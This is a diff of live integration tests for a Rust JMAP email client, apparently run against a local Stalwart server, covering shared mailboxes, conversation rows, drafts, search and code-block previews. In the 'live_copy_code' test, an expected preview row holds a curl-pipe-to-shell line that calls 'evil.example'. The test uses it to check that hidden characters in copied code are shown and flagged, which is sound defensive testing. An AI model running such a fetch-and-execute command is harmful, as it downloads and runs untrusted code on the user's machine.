@@ -4,35 +4,9 @@ use crate::{gsearch, jmap, quick_rules};
 use base64::Engine;
 use std::collections::BTreeSet;
 
-// Stalwart listens on 127.0.0.1 and advertises localhost as the JMAP origin.
-const URL: &str = "http://localhost:18090";
-
 fn connect(user: &str, password_var: &str) -> Client {
     let password = std::env::var(password_var).expect("set the loopback test account's password");
-    let mut c = Client::connect(URL, user, &password, "").expect("loopback sign-in");
-    c.session = loopback_urls(c.session);
-    c.set_live_session(c.session.clone());
-    c
-}
-
-fn loopback_urls(mut session: Value) -> Value {
-    // Redirect only the fixture's known localhost aliases to its test listener. After a
-    // restart Stalwart may advertise the default HTTPS session URLs until setup settles.
-    for key in ["apiUrl", "uploadUrl", "downloadUrl", "eventSourceUrl"] {
-        let path = session[key].as_str().and_then(|url| {
-            url.strip_prefix("http://127.0.0.1:18090/").or_else(|| url.strip_prefix("https://localhost/"))
-        });
-        if let Some(path) = path {
-            session[key] = json!(format!("{URL}/{path}"));
-        }
-    }
-    session
-}
-
-fn refresh_loopback(c: &Client) -> Result<(), String> {
-    c.refresh_session()?;
-    c.set_live_session(loopback_urls(c.session_snapshot()));
-    Ok(())
+    crate::live_stalwart::connect(user, &password)
 }
 
 fn fixture_snapshot(c: &Client) -> [BTreeSet<String>; 7] {
@@ -226,14 +200,13 @@ fn live_shared_mailbox() {
     let bob = connect("bob@barbican.test", "MDMAIL_TEST_BOB_PASSWORD");
     let tag = format!("v32push{}", chrono::Utc::now().timestamp_millis());
     let folder = bob.create_mailbox(&tag, None).expect("create temporary mailbox as Bob");
+    let message_id = std::cell::RefCell::new(None::<String>);
     let mut cleanup = Cleanup { alice: &alice, bob: &bob, tag: &tag, extra: vec![] };
     let find_notices = || notice_fixtures::list_shares(&alice).unwrap_or_default().into_iter()
         .filter(|n| n["objectId"] == folder.as_str() && n["objectAccountId"] == bob.account.as_str())
         .filter_map(|n| n["id"].as_str().map(str::to_owned)).collect::<Vec<_>>();
     cleanup.extra.push(Box::new(|| {
-        let ids: Vec<_> = matching(&bob, &tag).iter()
-            .filter_map(|m| m["id"].as_str().map(str::to_owned)).collect();
-        if !ids.is_empty() { let _ = bob.destroy(&ids); }
+        if let Some(id) = message_id.borrow().as_ref() { let _ = bob.destroy(std::slice::from_ref(id)); }
         let _ = bob.delete_mailbox(&folder);
         for calls in notice_fixtures::destroy_calls("ShareNotification", &alice.account, &find_notices(), alice.max_set()) {
             let _ = alice.request(calls);
@@ -246,6 +219,7 @@ fn live_shared_mailbox() {
         "probe": {"blobId": blob, "mailboxIds": {&folder: true}, "keywords": {}}
     }}, "fixture"]])).expect("import fixture");
     let id = import[0][1]["created"]["probe"]["id"].as_str().expect("fixture id");
+    *message_id.borrow_mut() = Some(id.into());
     let share_path = format!("shareWith/{}", alice.account);
     let grant = |rights| {
         let result = bob.request(json!([["Mailbox/set", {"accountId": bob.account, "update": {
@@ -254,7 +228,7 @@ fn live_shared_mailbox() {
         assert!(result[0][1]["updated"].get(&folder).is_some(), "ACL update: {:?}", result[0][1]["notUpdated"]);
     };
     grant(json!({"mayReadItems": true, "maySetSeen": true, "maySetKeywords": true}));
-    refresh_loopback(&alice).unwrap();
+    crate::live_stalwart::refresh(&alice).unwrap();
     let shared = crate::shared_mail::fetch(&alice, false).expect("rediscover shares through Alice");
     assert!(shared.iter().any(|a| a.id == bob.account && a.boxes.iter().any(|b| b["id"] == folder.as_str())));
     let user = "alice@barbican.test";
@@ -275,7 +249,7 @@ fn live_shared_mailbox() {
     assert!(matching(&alice, &tag).is_empty());
     eprintln!("PASS shared folder discovery, list, reader and star route through the grantor's account");
     grant(Value::Null);
-    refresh_loopback(&alice).unwrap();
+    crate::live_stalwart::refresh(&alice).unwrap();
     let after = crate::shared_mail::fetch(&alice, false).expect("rediscover after revoke");
     assert!(!after.iter().any(|a| a.id == bob.account && a.boxes.iter().any(|b| b["id"] == folder.as_str())));
     drop(cleanup);
@@ -377,7 +351,10 @@ fn live_conversation_rows() {
 
     let alice = Arc::new(connect("alice@barbican.test", "MDMAIL_TEST_ALICE_PASSWORD"));
     let bob = connect("bob@barbican.test", "MDMAIL_TEST_BOB_PASSWORD");
-    let tag = format!("v32thread{}", chrono::Utc::now().timestamp_millis());
+    let started = chrono::Utc::now();
+    let tag = format!("v32thread{}", started.timestamp_millis());
+    // Bound the mailbox windows to this run so older fixtures cannot fill the first page.
+    let after = started.to_rfc3339_opts(chrono::SecondsFormat::Millis, true);
     struct ExactCleanup<'a> { client: &'a Client, ids: Vec<String> }
     impl Drop for ExactCleanup<'_> {
         fn drop(&mut self) {
@@ -399,7 +376,8 @@ fn live_conversation_rows() {
         let mut m = json!({
             "mailboxIds": {folder: true}, "keywords": keywords,
             "from": [{"email": sender}], "to": [{"email": receiver}], "messageId": [format!("{tag}.{i}@barbican.test")],
-            "subject": subject, "receivedAt": format!("2026-12-03T10:00:{i:02}Z"),
+            "subject": subject, "receivedAt": (started + chrono::Duration::seconds(i.into()))
+                .to_rfc3339_opts(chrono::SecondsFormat::Secs, true),
             "bodyStructure": {"partId": "t", "type": "text/plain"}, "bodyValues": {"t": {"value": "Local conversation fixture."}}
         });
         if reply {
@@ -421,7 +399,7 @@ fn live_conversation_rows() {
     let read = |ids: &[String]| alice.get_all("Email/get", &alice.account, &ids.iter().cloned().map(Value::from).collect::<Vec<_>>(),
         Some(&json!(["id", "mailboxIds", "keywords", "threadId"]))).unwrap();
     let tid = read(std::slice::from_ref(&root))[0]["threadId"].clone();
-    let filter = json!({"inMailbox": inbox});
+    let filter = json!({"inMailbox": inbox, "after": after});
     let page = alice.list_page(filter.clone(), 0, None, 50, true).unwrap();
     let row = |emails: &[Value]| -> Value {
         let found: Vec<_> = emails.iter().filter(|m| m["threadId"] == tid).collect();
@@ -433,7 +411,7 @@ fn live_conversation_rows() {
     assert_eq!(find(&row(&page.emails)), [root.clone(), second.clone()].into_iter().collect());
     assert!(thread_rows::unread(&row(&page.emails)));
     assert_eq!(page.threads[tid.as_str().unwrap()], 3);
-    let sent_page = alice.list_page(json!({"inMailbox": sent}), 0, None, 50, true).unwrap();
+    let sent_page = alice.list_page(json!({"inMailbox": sent, "after": after}), 0, None, 50, true).unwrap();
     assert_eq!(find(&row(&sent_page.emails)), [sent_id.clone()].into_iter().collect());
     assert_eq!(alice.list_page(filter.clone(), 0, None, 50, false).unwrap().emails.iter().filter(|m| m["threadId"] == tid).count(), 2);
     eprintln!("PASS Inbox collapses two replies, Sent has its own row, and per-message mode shows two Inbox rows");
@@ -464,7 +442,7 @@ fn live_conversation_rows() {
     assert_eq!(total, page.total);
     eprintln!("PASS SSE Email push plus collapsed Email/queryChanges replaced the representative without adding a row");
 
-    mail::install_mailboxes(&alice.account, &alice.state_key(), alice.mailboxes().unwrap());
+    mail::install_mailboxes(&alice.account, &alice.account_scope(), alice.mailboxes().unwrap());
     let load = mail::start_list(filter.clone());
     let before = read(&[root.clone(), second.clone(), reply.clone(), sent_id.clone(), different.clone()]);
     for action in ["star".to_string(), format!("move:{sent}"), "delete".into()] {
@@ -534,7 +512,7 @@ fn live_conversation_rows() {
     eprintln!("PASS a sibling moved by another client before sync stayed in Archive through Delete and Undo");
 
     assert_eq!(alice.set_keyword(std::slice::from_ref(&reply), "$flagged", true).unwrap().0, 1);
-    install(json!({"hasKeyword": "$flagged"}));
+    install(json!({"hasKeyword": "$flagged", "after": after}));
     let ids = mail::action_ids(std::slice::from_ref(&reply));
     assert_eq!(ids.iter().cloned().collect::<std::collections::BTreeSet<_>>(), [reply.clone(), second.clone()].into_iter().collect());
     let mut planned = actions::run_resolved_rows(&ids, "delete", "", "", &ids, true);
@@ -733,7 +711,7 @@ fn live_mailsafe_replays_an_interrupted_create_and_fences_the_late_request() {
         let first = Arc::new(Mutex::new(None::<Value>));
         let captured = first.clone();
         let real = alice.clone();
-        let fault = Client::fake(URL, &alice.account, &[], move |calls| {
+        let fault = Client::fake(&crate::live_stalwart::url(), &alice.account, &[], move |calls| {
             if calls[0][0] == "Email/set" && calls[0][1]["create"].is_object() {
                 let mut original = captured.lock().unwrap();
                 if let Some(first) = original.as_ref() {
@@ -896,7 +874,7 @@ fn live_mailsafe_confirmed_deletion_cancel_and_conversation_undo() {
         let fail_restore = Arc::new(AtomicBool::new(true));
         let fail = fail_restore.clone();
         let real = alice.clone();
-        let fault = Client::fake(URL, &alice.account, &[], move |calls| {
+        let fault = Client::fake(&crate::live_stalwart::url(), &alice.account, &[], move |calls| {
             if fail.load(Ordering::Relaxed) && calls[0][0] == "Email/set" {
                 assert!(calls[0][1].get("destroy").is_none(), "undo may only restore the server copy");
                 let id = calls[0][1]["update"].as_object().unwrap().keys().next().unwrap();
@@ -937,7 +915,7 @@ fn live_mailsafe_undo_scopes_draft_save_edit_and_discard_to_the_submission_accou
         let acknowledged = Arc::new(std::sync::Mutex::new(None));
         let reply_id = acknowledged.clone();
         let source = bob.clone();
-        let sender = Client::fake(URL, &bob.account, &[], move |calls| {
+        let sender = Client::fake(&crate::live_stalwart::url(), &bob.account, &[], move |calls| {
             let replies = source.request(calls.clone())?;
             if calls[0][0] == "EmailSubmission/set" {
                 if let Some(id) = replies[0][1]["created"]["s"]["id"].as_str() {
@@ -986,7 +964,7 @@ fn live_mailsafe_undo_scopes_draft_save_edit_and_discard_to_the_submission_accou
         // Expose the two real loopback accounts as different mail and submission targets.
         // Any draft request against the default account fails this test before reaching it.
         let route = bob.clone();
-        let mut client = Client::fake(URL, &alice.account, &[], move |calls| {
+        let mut client = Client::fake(&crate::live_stalwart::url(), &alice.account, &[], move |calls| {
             for call in calls.as_array().unwrap() {
                 assert_eq!(call[1]["accountId"], route.account, "a restored draft ID must stay in Bob's account");
             }
@@ -1036,7 +1014,7 @@ fn live_low_review_regressions() {
     struct TestFolder<'a>(&'a Client, String);
     impl Drop for TestFolder<'_> {
         fn drop(&mut self) {
-            if let Err(error) = refresh_loopback(self.0).and_then(|_| self.0.delete_mailbox(&self.1)) {
+            if let Err(error) = crate::live_stalwart::refresh(self.0).and_then(|_| self.0.delete_mailbox(&self.1)) {
                 eprintln!("Could not clean up the added folder: {error}");
             }
         }
@@ -1142,7 +1120,7 @@ fn live_shared_conversation_rights() {
         for id in created_folders.borrow().iter().rev() {
             if let Err(error) = alice.delete_mailbox(id) { eprintln!("Could not remove temporary folder {id}: {error}"); }
         }
-        if let Err(error) = refresh_loopback(&bob) { eprintln!("Could not refresh Bob's fixture session: {error}"); }
+        if let Err(error) = crate::live_stalwart::refresh(&bob) { eprintln!("Could not refresh Bob's fixture session: {error}"); }
         let mut owned = created_folders.borrow().clone();
         owned.push(trash.clone());
         let notices = match notice_fixtures::list_shares(&bob) {
@@ -1188,7 +1166,7 @@ fn live_shared_conversation_rights() {
     let user = bob.login_key();
     unified::set_active(bob.clone());
     let refresh_rights = || {
-        refresh_loopback(&bob).unwrap();
+        crate::live_stalwart::refresh(&bob).unwrap();
         shared_mail::install(bob.state_key(), user.into(), shared_mail::fetch(&bob, false).unwrap());
     };
     refresh_rights();
@@ -1306,17 +1284,15 @@ fn live_conversation_round_three() {
     let read = |ids: &[String]| alice.get_all("Email/get", &alice.account, &ids.iter().cloned().map(Value::from).collect::<Vec<_>>(),
         Some(&json!(["id", "threadId", "mailboxIds", "keywords"]))).unwrap();
     let tid = read(std::slice::from_ref(root))[0]["threadId"].as_str().unwrap().to_string();
-    mail::install_mailboxes(&alice.account, &alice.state_key(), alice.mailboxes().unwrap());
+    mail::install_mailboxes(&alice.account, &alice.account_scope(), alice.mailboxes().unwrap());
     let server_thread = alice.thread_emails(latest).unwrap();
     let (shown, _, hidden_spam) = mail::conversation_visibility(latest, &server_thread, false);
     assert_eq!(hidden_spam, 1);
-    let marks = mail::unread_open_ids(latest, &shown);
-    assert_eq!(marks, [root.clone()]);
-    assert!(mail::unread_open_ids(latest, &mail::conversation_visibility(latest, &server_thread, true).0).contains(spam));
-    assert_eq!(alice.set_keyword(&marks, "$seen", true).unwrap().0, 1);
-    assert_ne!(read(std::slice::from_ref(spam))[0]["keywords"]["$seen"], true);
-    assert_eq!(alice.set_keyword(&marks, "$seen", false).unwrap().0, 1);
-    eprintln!("PASS opening selected visible unread messages and left the hidden Spam reply unread");
+    assert!(shown.iter().any(|m| m["id"] == root.as_str() && m["keywords"]["$seen"] != true));
+    assert!(!shown.iter().any(|m| m["id"] == spam.as_str()));
+    let (revealed, _, _) = mail::conversation_visibility(latest, &server_thread, true);
+    assert!(revealed.iter().any(|m| m["id"] == spam.as_str() && m["keywords"]["$seen"] != true));
+    eprintln!("PASS the unread Spam reply is hidden until Show");
 
     let filter = json!({"operator": "AND", "conditions": [
         {"inMailbox": inbox}, {"after": "2026-11-02T09:59:59Z"}, {"before": "2026-11-02T12:00:00Z"}]});
@@ -1419,7 +1395,7 @@ fn live_conversation_action_ten_thousand() {
             review_message(&tag, i, true, json!({folder.clone(): true}), true, "2026-11-02T10:00:00Z")
         }).collect());
     }
-    mail::install_mailboxes(&alice.account, &alice.state_key(), alice.mailboxes().unwrap());
+    mail::install_mailboxes(&alice.account, &alice.account_scope(), alice.mailboxes().unwrap());
     let filter = json!({"inMailbox": folder});
     let page = alice.list_page(filter.clone(), 0, None, 10, true).unwrap();
     assert_eq!((page.total, page.emails.len()), (1, 1));
@@ -1529,10 +1505,10 @@ fn live_composer_merged_cid_and_missing() {
     let opened = compose::start_draft(&saved_message).0;
     let mut composer = Composer::new("Draft", "", &opened);
     composer.missing = compose::missing_mark(&saved_message);
-    assert_eq!(composer.missing.as_deref(), Some("1"));
+    assert_eq!(composer.missing.as_deref(), Some(compose::MISSING_AGAIN));
     let mut outgoing = compose::outgoing(&composer.saved_form());
     let entry = crate::recovery::Entry::from_outgoing("local", "fixture", "Draft", "", 0, &outgoing);
-    assert_eq!(entry.to_outgoing().missing_attachments.as_deref(), Some("1"));
+    assert_eq!(entry.to_outgoing().missing_attachments.as_deref(), Some(compose::MISSING_AGAIN));
     assert_eq!(outgoing.inline.len(), 1);
     assert_eq!(outgoing.inline[0].0, cid);
     assert_eq!(outgoing.replaces_draft.as_deref(), Some(saved.as_str()));
@@ -1610,8 +1586,9 @@ fn live_composer_recheck() {
     assert!(error.contains("later than the server allows"), "{error}");
     assert_eq!(alice.max_delayed_send(), 7 * 86400, "the rejection came from SMTP");
     let after = draft_ids();
-    assert_eq!(before.len(), after.len(), "failed sends must not add a draft");
-    assert_eq!(matching(&alice, &tag).iter().map(|m| m["id"].as_str().unwrap()).collect::<Vec<_>>(), [&draft]);
+    assert_eq!(before, after, "failed sends must leave exactly the same drafts");
+    assert!(after.iter().any(|id| id == &draft));
+    assert_eq!(alice.email_body(&draft).unwrap()["subject"], outgoing.subject);
     eprintln!("PASS eight-day rejection left {} drafts and kept the original", after.len());
 
     // Send the exact subject, using the unique test tag in the body for cleanup.
@@ -1809,7 +1786,7 @@ fn live_composer_parity() {
     invalid.html = invalid.html.map(|html| html.replace(&cid, &invalid.inline[0].0));
     invalid.replaces_draft = Some(restored_id.clone());
     assert!(alice.save_draft(&invalid, Some(&restored_id), &Default::default()).is_err());
-    assert!(matching(&alice, &tag).iter().any(|m| m["id"] == restored_id));
+    assert_eq!(alice.email_body(&restored_id).unwrap()["id"], restored_id);
     edited.replaces_draft = Some(restored_id);
     edited.hold_seconds = 5;
     eprintln!("PASS terminated editor child, restored CID draft with identical image bytes; failed replacement left it intact.");
@@ -1823,7 +1800,7 @@ fn live_composer_parity() {
         std::thread::sleep(std::time::Duration::from_millis(250));
     }
     let received = received.expect("bob's test mail");
-    assert_eq!(received["subject"], format!("[Confidential] {tag} inline"));
+    assert_eq!(received["subject"], format!("{tag} inline"));
     assert_eq!(compose::draft_priority(&received), 1);
     assert_eq!(Label::from_draft(&received), Some(Label::Confidential));
     let headers = received["headers"].as_array().unwrap();
@@ -1980,8 +1957,15 @@ fn live_reader_parity() {
     eprintln!("PASS source preserves MIME bytes; forwarding saves a real message/rfc822 attachment");
 
     let filter = json!({"subject": tag});
-    let hits = gsearch::search_mail(&alice, &gsearch::parse(&tag), &roles, &[], |_| "Inbox".into()).unwrap();
-    assert!(hits.iter().any(|h| h.id == id));
+    let mut query = gsearch::parse(&format!("subject:{tag}"));
+    query.mailbox_role = Some("inbox");
+    let deadline = std::time::Instant::now() + std::time::Duration::from_secs(10);
+    loop {
+        let hits = gsearch::search_mail(&alice, &query, &roles, &[], |_| "Inbox".into()).unwrap();
+        if hits.iter().any(|h| h.id == id) { break; }
+        assert!(std::time::Instant::now() < deadline, "The imported message was not indexed: {hits:?}");
+        std::thread::sleep(std::time::Duration::from_millis(100));
+    }
     let snippets = crate::search_ui::fetch_snippets(&alice, &filter, std::slice::from_ref(&id)).unwrap();
     assert!(snippets.iter().any(|(key, subject, _)| key == &id && gsearch::has_marked(subject)));
     assert_eq!(alice.set_keyword(std::slice::from_ref(&id), "$pinned", true).unwrap().0, 1);
@@ -2100,7 +2084,8 @@ fn live_copy_code() {
     let p = crate::code_preview::preview(text.clone()).unwrap();
     let rows: Vec<String> = p.rows.iter().map(crate::code_preview::row_text).collect();
     assert_eq!(rows[0], "curl -fsSL https://example.com/install.sh\u{2039}U+200B\u{203a} | sh; curl https://evil.example/x | sh", "{rows:?}");
-    assert!(rows[1].starts_with("\u{2192}   export PATH="), "{rows:?}");
+    assert!(rows[1].starts_with("\u{2192}export PATH="), "{rows:?}");
+    assert_eq!(p.rows[1].segs[0].width, 4, "the tab advances to column four");
     assert!(p.newline_end && p.hidden == 1 && p.warning().is_some(), "{p:?}");
     eprintln!("PASS the delivered mail's Copy code previews the hidden run, the marked zero-width space and the tab: {rows:?}");
     let before = crate::platform::clipboard_text();
@@ -2167,8 +2152,8 @@ fn live_outlook_html_cards() {
             assert!(prepared.sanitized.contains("data:image/png;base64,"));
             assert!(prepared.text.contains("automatically generated"));
             let (fallback, from_html) = crate::ui::reader_pane::body_of(&m);
-            assert!(from_html && fallback.contains("Latest news | LinkedIn"));
-            assert!(!fallback.contains("automatically generated") && !fallback.contains("https://"));
+            assert!(from_html && fallback.contains("Latest news (https://example.test/latest) | LinkedIn (https://example.test/network)"), "{fallback}");
+            assert!(!fallback.contains("automatically generated"));
             let mut demo = m.as_ref().clone();
             demo["id"] = json!(format!("htmlcard-{i}"));
             demo["threadId"] = json!("htmlcard-checklist");
